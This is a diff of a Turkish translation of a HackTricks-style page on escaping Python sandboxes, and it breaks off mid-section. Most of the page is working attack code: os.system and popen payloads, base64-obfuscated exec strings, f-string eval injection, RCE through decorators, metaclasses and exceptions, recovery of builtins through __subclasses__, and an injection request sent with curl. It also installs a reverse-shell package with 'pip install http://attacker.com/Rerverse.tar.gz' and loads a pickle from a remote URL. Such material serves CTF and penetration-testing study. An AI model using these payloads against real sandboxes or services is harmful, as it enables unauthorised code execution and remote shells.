@@ -1,17 +1,17 @@
-# Python sandbox'larını atlatma
+# <span class="translation-source-anchor" id="bypass-python-sandboxes"></span>Python korumalı alanlarını aşma
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-Python sandbox korumalarını atlatıp keyfi komutlar çalıştırmak için bazı numaralar.<sup>[[1]](#references)[[2]](#references)</sup>
+Python korumalı alanı korumalarını aşmak ve rastgele komutlar çalıştırmak için bazı yöntemler şunlardır.<sup>[[1]](#references)[[2]](#references)</sup>
 
 {{#ref}}
 js2py-sandbox-escape-cve-2024-28397.md
 {{#endref}}
 
 
-## Komut Çalıştırma Kütüphaneleri
+## <span class="translation-source-anchor" id="command-execution-libraries"></span>Komut Çalıştırma Kitaplıkları
 
-Bilmeniz gereken ilk şey, önceden içe aktarılmış bir kütüphaneyle doğrudan kod çalıştırıp çalıştıramayacağınız veya bu kütüphanelerden herhangi birini içe aktarıp aktaramayacağınızdır:
+Bilmeniz gereken ilk şey, önceden içe aktarılmış bir kitaplıkla doğrudan kod çalıştırıp çalıştıramayacağınız veya aşağıdaki kitaplıklardan herhangi birini içe aktarıp aktaramayacağınızdır:
 
 ```python
 os.system("ls")
@@ -46,21 +46,21 @@ execfile('/usr/lib/python2.7/os.py')
 system('ls')
 ```
 
-_**open**_ ve _**read**_ fonksiyonlarının, python sandbox içindeki **dosyaları okumak** ve sandbox'ı **bypass** etmek için **execute** edebileceğiniz bir miktar kod **yazmak** amacıyla kullanışlı olabileceğini unutmayın.
+_**aç**_ ve _**oku**_ işlevlerinin Python korumalı alanında **dosyaları okumak** ve **biraz kod yazmak** için yararlı olabileceğini unutmayın sanal alanı **atlatmak** için **çalıştırabileceğin**
 
-> [!CAUTION] > **Python2 input()** fonksiyonu, program çökmeden önce python kodu çalıştırılmasına olanak tanır.
+> [!CAUTION] > **Python2 input()** işlevi, program çökmeden önce Python kodu çalıştırmaya olanak tanır.
 
-Python, **kütüphaneleri önce geçerli dizinden yüklemeye çalışır** (aşağıdaki komut python'un modülleri nereden yüklediğini yazdırır): `python3 -c 'import sys; print(sys.path)'`
+Python önce **kitaplıkları geçerli dizinden yüklemeye çalışır** (aşağıdaki komut, Python'ın modülleri nereden yüklediğini yazdırır): `python3 -c 'import sys; print(sys.path)'`
 
-![Python sandbox'larını bypass etme - Komut Çalıştırma Kütüphaneleri: Python, kütüphaneleri önce geçerli dizinden yüklemeye çalışır (aşağıdaki komut python'un modülleri nereden yüklediğini yazdırır...](<../../../images/image (559).png>)
+![Python korumalı alanlarını aşma - Komut Çalıştırma Kitaplıkları: Python önce kitaplıkları geçerli dizinden yüklemeye çalışır (aşağıdaki komut, Python'ın modülleri nereden yüklediğini yazdırır...](<../../../images/image (559).png>)
 
-## Varsayılan yüklü python paketleriyle pickle sandbox'ını bypass etme
+## <span class="translation-source-anchor" id="bypass-pickle-sandbox-with-the-default-installed-python-packages"></span>Varsayılan olarak yüklü Python paketleriyle pickle korumalı alanını aşma
 
-### Varsayılan paketler
+### <span class="translation-source-anchor" id="default-packages"></span>Varsayılan paketler
 
-Önceden yüklenmiş paketlerin **listesini** burada bulabilirsiniz: [https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html](https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html)\
-Bir pickle içinden, sistemde yüklü **herhangi bir kütüphaneyi** python ortamına **import** ettirebileceğinizi unutmayın.\
-Örneğin, aşağıdaki pickle yüklendiğinde pip kütüphanesini import ederek kullanır:
+Burada **önceden yüklenmiş paketlerin listesini** bulabilirsiniz: [https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html](https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html)\
+Bir pickle aracılığıyla Python ortamına sistemde yüklü **herhangi bir kitaplığı içe aktarabileceğinizi** unutmayın.\
+Örneğin, aşağıdaki pickle yüklendiğinde pip kitaplığını içe aktarır:
 
 ```python
 #Note that here we are importing the pip library so the pickle is created correctly
@@ -77,44 +77,44 @@ print(base64.b64encode(pickle.dumps(P(), protocol=0)))
 
 pickle'ın nasıl çalıştığı hakkında daha fazla bilgi için şuraya bakın: [https://checkoway.net/musings/pickle/](https://checkoway.net/musings/pickle/).<sup>[[16]](#references)</sup>
 
-### Pip paketi
+### <span class="translation-source-anchor" id="pip-package"></span>Pip paketi
 
-**@isHaacK** tarafından paylaşılan trick
+**@isHaacK** tarafından paylaşılan yöntem
 
-`pip` veya `pip.main()` erişiminiz varsa, istediğiniz bir paketi yükleyip şu çağrıyı yaparak bir reverse shell elde edebilirsiniz:
+`pip` veya `pip.main()` erişiminiz varsa rastgele bir paket yükleyip şu çağrıyla ters bağlantılı kabuk elde edebilirsiniz:
 
 ```bash
 pip install http://attacker.com/Rerverse.tar.gz
 pip.main(["install", "http://attacker.com/Rerverse.tar.gz"])
 ```
 
-Reverse shell oluşturmak için paketi buradan indirebilirsiniz. Lütfen kullanmadan önce paketi **açıp `setup.py` dosyasını değiştirin ve reverse shell için IP adresinizi girin**:
+Ters bağlantılı kabuk oluşturmak için paketi buradan indirebilirsiniz. Kullanmadan önce **sıkıştırmasını açmanız, `setup.py` dosyasını değiştirmeniz ve ters bağlantılı kabuk için IP adresinizi girmeniz** gerektiğini unutmayın:
 
 {{#file}}
 Reverse.tar (1).gz
 {{#endfile}}
 
 > [!TIP]
-> Bu paketin adı `Reverse`. Ancak reverse shell'den çıktığınızda kurulumun geri kalanının başarısız olmasını sağlayacak şekilde özel olarak hazırlanmıştır; böylece ayrıldığınızda sunucuda **ek bir Python paketi kurulu kalmaz**.
+> Bu paketin adı `Reverse`. Ancak, ters bağlantılı kabuktan çıktığınızda kurulumun geri kalanının başarısız olması için özel olarak hazırlanmıştır; böylece ayrıldığınızda sunucuda **ek bir Python paketi kurulu bırakmamış** olursunuz.
 
-## Python ifadesi değerlendirme sondası
+## <span class="translation-source-anchor" id="python-expression-evaluation-probe"></span>Python ifade değerlendirme sondası
 
-Bir girdinin Python ifadesi olarak değerlendirildiği anlaşılıyorsa, zararsız bir `str()` çağrısı, sonucun olduğu gibi yansıtılmak yerine çalıştırıldığını doğrulamaya yardımcı olabilir. Tırnakları injection bağlamına uyarlayın:<sup>[[19]](#references)</sup>
+Bir girdinin Python ifadesi olarak değerlendirildiği anlaşılıyorsa, zararsız bir `str()` çağrısı sonucun olduğu gibi yansıtılmak yerine çalıştırıldığını doğrulamaya yardımcı olabilir. Tırnakları enjeksiyon bağlamına göre uyarlayın:<sup>[[19]](#references)</sup>
 
 ```python
 "+str(True)+"  # If True is printed, the expression was evaluated.
 ```
 
-Bu probe'u tek başına, keyfi ifadelerin veya işletim sistemi komutlarının çalıştırılabildiğinin kanıtı olarak değerlendirmeyin; sink yalnızca kısıtlı bir ifade dilini destekliyor olabilir.
+Bu sondayı tek başına, rastgele ifadelerin veya işletim sistemi komutlarının çalıştırılabildiğinin kanıtı olarak değerlendirmeyin; hedef yalnızca kısıtlı bir ifade dilini destekliyor olabilir.
 
-İlgili web giriş noktaları: [server-side template injection](../../../pentesting-web/ssti-server-side-template-injection/README.md) ve [deserialization](../../../pentesting-web/deserialization/README.md).
+İlgili web giriş noktaları: [sunucu taraflı şablon enjeksiyonu](../../../pentesting-web/ssti-server-side-template-injection/README.md) ve [serileştirme kaldırma](../../../pentesting-web/deserialization/README.md).
 
-## Python kodunu eval etme
+## <span class="translation-source-anchor" id="eval-ing-python-code"></span>Python kodunu eval etme
 
 > [!WARNING]
-> exec, çok satırlı dizelere ve ";" kullanımına izin verir; eval ise vermez (walrus operatörünü kontrol edin)
+> exec'in çok satırlı dizelere ve ";" karakterine izin verdiğini, ancak eval'in vermediğini unutmayın (walrus operatörünü kontrol edin)
 
-Belirli karakterler yasaksa, kısıtlamayı **bypass** etmek için **hex/octal/B64** gösterimini kullanabilirsiniz:
+Belirli karakterler yasaksa kısıtlamayı **atlatmak** için **hex/octal/B64** gösterimini kullanabilirsiniz:
 
 ```python
 exec("print('RCE'); __import__('os').system('ls')") #Using ";"
@@ -137,9 +137,9 @@ exec('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='.decode("base64")) #Only python2
 exec(__import__('base64').b64decode('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='))
 ```
 
-### F-string yeniden değerlendirme sink'leri
+### <span class="translation-source-anchor" id="f-string-re-evaluation-sinks"></span>F-string'leri yeniden değerlendirme açıkları
 
-Farklı ama çok yaygın bir hata, **saldırganın kontrolündeki verileri bir string'e ekleyip ardından bu string'i f-string olarak değerlendirmektir**. Bu, **Jinja/SSTI değildir**; Python yorumlayıcısı, ikinci değerlendirme adımında `{...}` içine yerleştirilen her şeyi çalıştırır:<sup>[[10]](#references)</sup>
+Yaygın olan bir başka hata da **saldırganın denetimindeki verileri bir dizenin içine ekleyip ardından bu dizeyi f-string olarak değerlendirmektir**. Bu, Jinja/SSTI **değildir** ; Python yorumlayıcısı, ikinci değerlendirme adımında `{...}` içine yerleştirilen her şeyi çalıştırır:<sup>[[10]](#references)</sup>
 
 ```python
 def template(first, last, gender):
@@ -157,26 +157,26 @@ eval(f"f'''{s}'''")
 # '5'
 ```
 
-Yani, süslü parantezlere, tırnak işaretlerine, noktalara, alt çizgilere ve parantezlere izin veriliyorsa, aşağıdaki gibi bir payload genellikle command execution sağlar:
+Süslü parantezlere, tırnak işaretlerine, noktalara, alt çizgilere ve parantezlere izin veriliyorsa, aşağıdaki gibi bir yük genellikle komut çalıştırmayı sağlar:
 
 ```python
 {__import__("os").popen("id").read()}
 ```
 
-Boşluklar veya shell metakarakterleri filtreleniyorsa, komutu Base64 ile kodlayıp ifade içinde çözün:
+Boşluklar veya kabuk meta karakterleri filtreleniyorsa komutu Base64 ile sarıp ifade içinde çözün:
 
 ```python
 {__import__("os").popen(__import__("base64").b64decode("aWQK").decode()).read()}
 ```
 
-Yararlı arama kalıpları:
+İşe yarar arama örüntüleri:
 
 - `eval(f"f'''{user_input}'''")`
 - `eval(f'f"{user_input}"')`
-- Kullanıcı verileriyle bir şablon oluşturup ardından oluşturulan metin üzerinde `eval`, `exec` veya `compile` çağıran kod
-- Karakterleri regex'lerle doğrulayan ancak `{}` ve tırnak işaretlerine yine de izin veren XML/JSON işleyicileri
+- Kullanıcı verileriyle şablon oluşturan ve ardından yeniden oluşturulan dize üzerinde `eval`, `exec` veya `compile` çağıran kod
+- Karakterleri regex'lerle doğrularken `{}` ve tırnak işaretlerine yine de izin veren XML/JSON işleyicileri
 
-Ham XML/byte verilerini `request.data` üzerinden ayrıştıran bir Flask endpoint'inin arkasında sink varsa `curl -d` komutunun varsayılan olarak `application/x-www-form-urlencoded` kullandığını ve bunun `request.data` değerini boş bırakabileceğini unutmayın. Bunun yerine **form olmayan** bir içerik türü kullanın:
+Açık, `request.data` üzerinden ham XML/byte ayrıştıran bir Flask uç noktasının arkasındaysa `curl -d` komutunun varsayılan olarak `application/x-www-form-urlencoded` kullandığını ve bunun `request.data`'yı boş bırakabileceğini unutmayın. Bunun yerine **form olmayan** bir içerik türü kullanın:
 
 ```bash
 curl http://127.0.0.1:54321/addPatient \
@@ -185,7 +185,7 @@ curl http://127.0.0.1:54321/addPatient \
   -d '<patient><firstname>a</firstname><lastname>b</lastname><sender_app>app</sender_app><timestamp>1</timestamp><birth_date>01/01/2000</birth_date><gender>{2+3}</gender></patient>'
 ```
 
-### Python kodunu eval etmeye izin veren diğer kütüphaneler
+### <span class="translation-source-anchor" id="other-libraries-that-allow-to-eval-python-code"></span>Python kodunu eval etmeye izin veren diğer kütüphaneler
 
 ```python
 #Pandas
@@ -201,15 +201,15 @@ df.query("@pd.read_pickle('http://0.0.0.0:6334/output.exploit')")
 df.query("@pd.annotations.__class__.__init__.__globals__['__builtins__']['eval']('print(1)')")
 ```
 
-Ayrıca PDF oluşturuculardaki gerçek dünyadan sandbox'lı evaluator kaçışına da bakın:
+PDF oluşturucularındaki gerçek dünyadan bir korumalı alan değerlendiricisi kaçışı örneğine de bakın:
 
-- ReportLab/xhtml2pdf üçlü köşeli parantezli [[[...]]] ifade değerlendirmesi → RCE (CVE-2023-33733). Bu açık, değerlendirilen özniteliklerden (örneğin font color) function.__globals__ ve os.system'e erişmek için rl_safe_eval'i kötüye kullanır ve render işleminin sorunsuz sürmesini sağlamak için geçerli bir değer döndürür.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
+- ReportLab/xhtml2pdf üçlü köşeli ayraç [[[...]]] ifade değerlendirmesi → RCE (CVE-2023-33733). Bu açık, değerlendirilen öznitelikler üzerinden function.__globals__ ve os.system'e erişmek için rl_safe_eval'i kötüye kullanır (örneğin, yazı tipi rengi) ve oluşturma işleminin sorunsuz sürmesi için geçerli bir değer döndürür.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 {{#ref}}
 reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 {{#endref}}
 
-## Operatörler ve kısa hileler
+## <span class="translation-source-anchor" id="operators-and-short-tricks"></span>Operatörler ve kısa yollar
 
 ```python
 # walrus operator allows generating variable inside a list
@@ -220,13 +220,13 @@ reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 ## This is very useful for code injected inside "eval" as it doesn't support multiple lines or ";"
 ```
 
-## Yapısal desen eşleştirmeyi örtük bir öznitelik okuması olarak kullanma
+## <span class="translation-source-anchor" id="structural-pattern-matching-as-an-implicit-attribute-read"></span>Örtük öznitelik okuması olarak yapısal örüntü eşleştirme
 
-Python 3.10+ sürümünde, bir sınıf deseni önce `isinstance(subject, Class)` denetimini yapar. Konumsal bir desen için Python, konumları `Class.__match_args__` üzerinden eşler ve bu öznitelikleri dahili olarak subject nesnesinden okur.<sup>[[18]](#references)</sup>
+Python 3.10 ve sonrasında bir sınıf örüntüsü önce `isinstance(subject, Class)` denetimini yapar. Konumsal bir örüntüde Python, konumları `Class.__match_args__` üzerinden eşler ve bu öznitelikleri dahili olarak özneden okur.<sup>[[18]](#references)</sup>
 
-Yalnızca `ast.Attribute` okumalarını veya `getattr()` çağrılarını reddeden bir AST filtresi, bu `ast.MatchClass` yolunu gözden kaçırabilir. Bunun çalışması için `match/case` yapısına izin verilmeli ve `__match_args__` değeri değiştirilebilen eşleşen bir sınıf bulunmalıdır; incelenen nesne aynı kısıtlamayı uygulayan bir proxy ile sarılmışsa bu bir bypass değildir.<sup>[[17]](#references)</sup>
+Yalnızca `ast.Attribute` okumalarını veya `getattr()` çağrılarını reddeden bir AST filtresi bu `ast.MatchClass` yolunu gözden kaçırabilir. Bunun için `match/case` kullanımına izin verilmesi ve `__match_args__` değeri değiştirilebilen eşleşen bir sınıf gerekir; incelenen nesne aynı kısıtlamayı uygulayan bir proxy ile sarılmışsa bu bir atlatma yöntemi değildir.<sup>[[17]](#references)</sup>
 
-Örneğin, açığa çıkarılan builtins içinde `__build_class__` bulunmasa bile `namedtuple()` değiştirilebilir bir sınıf sağlayabilir. Düz dunder dizeleri filtreleniyorsa, adı çalışma zamanında oluşturun. Aşağıdaki desen, `__reduce_ex__` değerini gönderilen öznitelik sözdizimiyle okumadan alır; bildirilen sandbox'ta, 4. protokol yeniden oluşturma tarifinin ilk öğesi olarak gerçek Python fonksiyonu `copyreg.__newobj__` değerini verdi.<sup>[[17]](#references)</sup>
+Örneğin, erişime açılan yerleşik öğelerde `__build_class__` bulunmasa bile `namedtuple()` değiştirilebilir bir sınıf sağlayabilir. Dunder dizelerinin değişmez değerleri filtreleniyorsa adı çalışma zamanında oluşturun. Aşağıdaki örüntü, gönderilen öznitelik söz dizimi üzerinden okumadan `__reduce_ex__` öğesini alır; bildirilen korumalı alanda 4. protokol, yeniden oluşturma tarifinin ilk öğesi olarak gerçek Python işlevi `copyreg.__newobj__`'i verdi.<sup>[[17]](#references)</sup>
 
 ```python
 from collections import namedtuple
@@ -242,7 +242,7 @@ match Record(1):
 print(function)  # <function __newobj__ ...>
 ```
 
-İkinci bir sınıf kalıbının, `__globals__` değerini okuyabilmesi için önce bu gerçek fonksiyonla eşleşmesi gerekir. Bildirilen `_safe_type()` değişimi, `type(lambda: None)` için, fonksiyon örneği denetimini geçmesine rağmen **değiştirilebilir bir fonksiyon türü proxy’si** döndürüyordu. Yalnızca bu güvensiz proxy davranışı, aşağıdaki devam adımlarının orijinal `__builtins__` sözlüğünü ve içindeki `__import__` girdisini açığa çıkarmasını sağlar; gerçek ve değiştirilemez fonksiyon türü bu şekilde değiştirilemez. Sonraki import ve komut yürütme primitive’leri için [builtins recovery](#builtins) bölümüne bakın.<sup>[[17]](#references)</sup>
+İkinci bir sınıf örüntüsü, `__globals__` öğesini okuyabilmeden önce bu gerçek işlevle eşleşmelidir. Bildirilen `_safe_type()` ikamesi, `type(lambda: None)` için **değiştirilebilir bir işlev türü vekili** döndürdü; buna rağmen işlev örneği denetiminden geçti. Yalnızca bu güvenli olmayan vekil davranışı sayesinde aşağıdaki devam, özgün `__builtins__` sözlüğünü ve sözlükteki `__import__` girdisini açığa çıkarabilir; gerçek, değiştirilemez işlev türü bu şekilde değiştirilemez. Sonraki içe aktarma ve komut yürütme ilkelleri için [yerleşiklerin geri alınması](#builtins) bölümüne bakın.<sup>[[17]](#references)</sup>
 
 ```python
 FunctionProxy = type(lambda: None)  # vulnerable sandbox's replacement type()
@@ -253,9 +253,9 @@ match function:
         importer = real_builtins[dunder("import")]
 ```
 
-## Kodlamalar aracılığıyla korumaları aşma (UTF-7)
+## <span class="translation-source-anchor" id="bypassing-protections-through-encodings-utf-7"></span>Kodlamalarla korumaları aşma (UTF-7)
 
-[**Bu yazıda**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy) UFT-7, görünürdeki bir sandbox içinde keyfi Python kodu yüklemek ve çalıştırmak için kullanılıyor:<sup>[[11]](#references)</sup>
+[**Bu yazıda**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy) UFT-7, görünüşte yalıtılmış bir alanda keyfî Python kodu yüklemek ve çalıştırmak için kullanılıyor:<sup>[[11]](#references)</sup>
 
 ```python
 assert b"+AAo-".decode("utf_7") == "\n"
@@ -268,13 +268,13 @@ def f(x):
 """.lstrip()
 ```
 
-Diğer kodlamaları, ör. `raw_unicode_escape` ve `unicode_escape` kullanarak da bunu atlatmak mümkündür.
+`raw_unicode_escape` ve `unicode_escape` gibi başka kodlamalar kullanılarak da aşmak mümkündür.
 
-## Python'da çağrı yapmadan kod yürütme
+## <span class="translation-source-anchor" id="python-execution-without-calls"></span>Çağrı yapmadan Python çalıştırma
 
-Çağrı yapmanıza **izin vermeyen** bir Python jail içindeyseniz bile **keyfi fonksiyonları, kodu** ve **komutları** yürütmenin bazı yolları vardır.
+**Çağrı yapmanıza izin vermeyen** bir Python hapishanesindeyseniz, yine de **keyfî işlevleri ve kodu** ve **komutları** çalıştırmanın bazı yolları vardır.
 
-### [Dekoratörlerle](https://docs.python.org/3/glossary.html#term-decorator) RCE
+### <span class="translation-source-anchor" id="rce-with-decorators"></span>[süsleyicilerle](https://docs.python.org/3/glossary.html#term-decorator) RCE
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -298,13 +298,13 @@ X = exec(X)
 class _:pass
 ```
 
-### RCE: nesne oluşturma ve overloading
+### <span class="translation-source-anchor" id="rce-creating-objects-and-overloading"></span>Nesneler oluşturma ve aşırı yüklemeyle RCE
 
-Bir **sınıf tanımlayabilir** ve bu sınıftan bir **nesne oluşturabilirseniz**, **doğrudan çağırmanız** **gerekmeksizin** **tetiklenebilecek** farklı metotları **yazabilir/üzerine yazabilirsiniz**.
+Bir **sınıf tanımlayabilir** ve o sınıftan bir **nesne oluşturabilir** seniz, **farklı yöntemler yazabilir/üzerine yazabilirsiniz** ve bu yöntemler **onları doğrudan çağırmanız** **gerekmeksizin** **tetiklenebilen** .
 
-#### Özel sınıflarla RCE
+#### <span class="translation-source-anchor" id="rce-with-custom-classes"></span>Özel sınıflarla RCE
 
-Bazı **sınıf metotlarını** (_mevcut sınıf metotlarının üzerine yazarak veya yeni bir sınıf oluşturarak_) değiştirebilir ve böylece **doğrudan çağırmadan**, **tetiklendiklerinde** bu metotların **keyfi kod çalıştırmasını** sağlayabilirsiniz.
+Bazı **sınıf yöntemlerini** (_mevcut sınıf yöntemlerinin üzerine yazarak veya yeni bir sınıf oluşturarak_), doğrudan çağırmadan **tetiklendiklerinde** **keyfî kod çalıştıracak** şekilde değiştirebilirsiniz.
 
 ```python
 # This class has 3 different ways to trigger RCE without directly calling any function
@@ -356,9 +356,9 @@ __ior__ (k |= 'import os; os.system("sh")')
 __ixor__ (k ^= 'import os; os.system("sh")')
 ```
 
-#### [metaclasses](https://docs.python.org/3/reference/datamodel.html#metaclasses) kullanarak nesneler oluşturma
+#### <span class="translation-source-anchor" id="crating-objects-with-metaclasses"></span>Nesneleri [met sınıflarla](https://docs.python.org/3/reference/datamodel.html#metaclasses) oluşturma
 
-Metaclass'ların yapmamıza olanak tanıdığı temel şey, hedef sınıfı metaclass olarak kullanarak **constructor'ı doğrudan çağırmadan bir sınıfın örneğini oluşturmaktır**.<sup>[[15]](#references)</sup>
+Met sınıfların yapmamıza olanak tanıdığı temel şey, hedef sınıfı met sınıf olarak kullanan yeni bir sınıf oluşturarak **kurucuyu doğrudan çağırmadan bir sınıfın örneğini oluşturmaktır** .<sup>[[15]](#references)</sup>
 
 ```python
 # Code from https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/ and fixed
@@ -375,9 +375,9 @@ Sub['import os; os.system("sh")']
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-#### Exception kullanarak nesne oluşturma
+#### <span class="translation-source-anchor" id="creating-objects-with-exceptions"></span>İstisnalarla nesne oluşturma
 
-Bir **exception tetiklendiğinde**, constructor'ı doğrudan çağırmanız gerekmeden **Exception** türünde bir nesne **oluşturulur** ([**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)'den bir numara):
+Bir **istisna tetiklendiğinde** , kurucuyu doğrudan çağırmanıza gerek kalmadan **Exception** türünde bir nesne **oluşturulur** (şu kişiden alınmış bir numara: [**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)):
 
 ```python
 class RCE(Exception):
@@ -399,7 +399,7 @@ except Klecko as k:
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-### Daha Fazla RCE
+### <span class="translation-source-anchor" id="more-rce"></span>Daha fazla RCE
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -423,7 +423,7 @@ __builtins__.__import__ = X
 {}[1337]
 ```
 
-### builtins help ve license ile dosya oku
+### <span class="translation-source-anchor" id="read-file-with-builtins-help--license"></span>Yerleşik help ve license ile dosya okuma
 
 ```python
 __builtins__.__dict__["license"]._Printer__filenames=["flag"]
@@ -434,24 +434,24 @@ with (a as b):
     pass
 ```
 
-## Yerleşik Fonksiyonlar
+## <span class="translation-source-anchor" id="builtins"></span>Yerleşikler
 
-- [**Python 2'nin yerleşik fonksiyonları**](https://docs.python.org/2/library/functions.html)
-- [**Python 3'ün yerleşik fonksiyonları**](https://docs.python.org/3/library/functions.html)
+- [**Python 2'nin yerleşik işlevleri**](https://docs.python.org/2/library/functions.html)
+- [**Python 3'ün yerleşik işlevleri**](https://docs.python.org/3/library/functions.html)
 
-**`__builtins__`** nesnesine erişebiliyorsanız kütüphaneleri içe aktarabilirsiniz (son bölümde gösterilen başka bir string gösterimini de burada kullanabileceğinizi unutmayın):
+**`__builtins__`** nesnesine erişebiliyorsanız kütüphaneleri içe aktarabilirsiniz (son bölümde gösterilen başka bir dize gösterimini de burada kullanabileceğinizi unutmayın):
 
 ```python
 __builtins__.__import__("os").system("ls")
 __builtins__.__dict__['__import__']("os").system("ls")
 ```
 
-### Builtins Olmadan
+### <span class="translation-source-anchor" id="no-builtins"></span>Builtins Olmadan
 
-`__builtins__` olmadığında hiçbir şeyi import edemez, hatta dosyaları okuyup yazamazsınız; çünkü **tüm global fonksiyonlar** (`open`, `import`, `print`...) **yüklenmemiştir**.\
-Ancak **Python varsayılan olarak belleğe birçok modül yükler**. Bu modüller zararsız görünebilir, fakat bazıları içlerinde **tehlikeli** işlevleri de import eder ve bunlara erişerek **arbitrary code execution** elde etmek bile mümkün olabilir.<sup>[[4]](#references)[[5]](#references)</sup>
+`__builtins__` yoksa hiçbir şeyi içe aktaramaz, hatta dosyaları okuyup yazamazsınız; çünkü **tüm genel işlevler** (`open`, `import`, `print` gibi) **yüklenmemiştir**.\
+Ancak **python varsayılan olarak belleğe birçok modül yükler**. Bu modüller zararsız görünebilir, ancak bazıları içlerinde **tehlikeli işlevler de içe aktarır** ve bu işlevler **keyfi kod yürütme** elde etmek için kullanılabilir.<sup>[[4]](#references)[[5]](#references)</sup>
 
-Aşağıdaki örneklerde, yüklenmiş bu "**zararsız**" modüllerden bazılarını **kötüye kullanarak** içlerindeki **tehlikeli** **işlevlere** nasıl **erişebileceğinizi** görebilirsiniz.
+Aşağıdaki örneklerde, içlerindeki **tehlikeli** **işlevlere** **erişmek** için yüklenmiş olan bu "**zararsız**" modüllerden bazılarının nasıl **kötüye kullanılabileceğini** gözlemleyebilirsiniz.
 
 **Python2**
 
@@ -497,9 +497,9 @@ get_flag.__globals__['__builtins__']
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "builtins" in x.__init__.__globals__ ][0]["builtins"]
 ```
 
-[**Aşağıda,**](#recursive-search-of-builtins-globals) **builtins**’i bulabileceğiniz onlarca/**yüzlerce** **yeri** bulmak için daha büyük bir işlev var.
+[**Aşağıda daha büyük bir işlev**](#recursive-search-of-builtins-globals) verilmiştir; **builtins** öğelerini bulabileceğiniz onlarca/**yüzlerce** **yeri** bulmak için kullanabilirsiniz.
 
-#### Python2 ve Python3
+#### <span class="translation-source-anchor" id="python2-and-python3"></span>Python2 ve Python3
 
 ```python
 # Recover __builtins__ and make everything easier
@@ -507,7 +507,7 @@ __builtins__= [x for x in (1).__class__.__base__.__subclasses__() if x.__name__ 
 __builtins__["__import__"]('os').system('ls')
 ```
 
-### Builtins payload'ları
+### <span class="translation-source-anchor" id="builtins-payloads"></span>Builtins yükleri
 
 ```python
 # Possible payloads once you have found the builtins
@@ -517,9 +517,9 @@ __builtins__["__import__"]("os").system("ls")
 # See them below
 ```
 
-## Global ve local değişkenler
+## <span class="translation-source-anchor" id="globals-and-locals"></span>Globals ve locals
 
-**`globals`** ve **`locals`**'ı kontrol etmek, neleri kullanabileceğinizi öğrenmenin iyi bir yoludur.
+**`globals`** ve **`locals`** öğelerini denetlemek, nelere erişebileceğinizi anlamanın iyi bir yoludur.
 
 ```python
 >>> globals()
@@ -545,15 +545,15 @@ class_obj.__init__.__globals__
 [<class '_frozen_importlib._ModuleLock'>, <class '_frozen_importlib._DummyModuleLock'>, <class '_frozen_importlib._ModuleLockManager'>, <class '_frozen_importlib.ModuleSpec'>, <class '_frozen_importlib_external.FileLoader'>, <class '_frozen_importlib_external._NamespacePath'>, <class '_frozen_importlib_external._NamespaceLoader'>, <class '_frozen_importlib_external.FileFinder'>, <class 'zipimport.zipimporter'>, <class 'zipimport._ZipImportResourceReader'>, <class 'codecs.IncrementalEncoder'>, <class 'codecs.IncrementalDecoder'>, <class 'codecs.StreamReaderWriter'>, <class 'codecs.StreamRecoder'>, <class 'os._wrap_close'>, <class '_sitebuiltins.Quitter'>, <class '_sitebuiltins._Printer'>, <class 'types.DynamicClassAttribute'>, <class 'types._GeneratorWrapper'>, <class 'warnings.WarningMessage'>, <class 'warnings.catch_warnings'>, <class 'reprlib.Repr'>, <class 'functools.partialmethod'>, <class 'functools.singledispatchmethod'>, <class 'functools.cached_property'>, <class 'contextlib._GeneratorContextManagerBase'>, <class 'contextlib._BaseExitStack'>, <class 'sre_parse.State'>, <class 'sre_parse.SubPattern'>, <class 'sre_parse.Tokenizer'>, <class 're.Scanner'>, <class 'rlcompleter.Completer'>, <class 'dis.Bytecode'>, <class 'string.Template'>, <class 'cmd.Cmd'>, <class 'tokenize.Untokenizer'>, <class 'inspect.BlockFinder'>, <class 'inspect.Parameter'>, <class 'inspect.BoundArguments'>, <class 'inspect.Signature'>, <class 'bdb.Bdb'>, <class 'bdb.Breakpoint'>, <class 'traceback.FrameSummary'>, <class 'traceback.TracebackException'>, <class '__future__._Feature'>, <class 'codeop.Compile'>, <class 'codeop.CommandCompiler'>, <class 'code.InteractiveInterpreter'>, <class 'pprint._safe_key'>, <class 'pprint.PrettyPrinter'>, <class '_weakrefset._IterationGuard'>, <class '_weakrefset.WeakSet'>, <class 'threading._RLock'>, <class 'threading.Condition'>, <class 'threading.Semaphore'>, <class 'threading.Event'>, <class 'threading.Barrier'>, <class 'threading.Thread'>, <class 'subprocess.CompletedProcess'>, <class 'subprocess.Popen'>]
 ```
 
-[**Aşağıda,**](#recursive-search-of-builtins-globals) **globals**'ı bulabileceğiniz onlarca/**yüzlerce** **yer** bulmak için daha büyük bir fonksiyon var.
+[**Aşağıda daha büyük bir işlev**](#recursive-search-of-builtins-globals) verilmiştir; **globals** öğelerini bulabileceğiniz onlarca/**yüzlerce** **yeri** bulmak için kullanabilirsiniz.
 
-## Keyfi Çalıştırmayı Keşfetme
+## <span class="translation-source-anchor" id="discover-arbitrary-execution"></span>Keyfi Kod Yürütmeyi Keşfetme
 
-Burada, **yüklenmiş daha tehlikeli işlevleri** kolayca nasıl keşfedebileceğinizi açıklamak ve daha güvenilir exploit'ler önermek istiyorum.
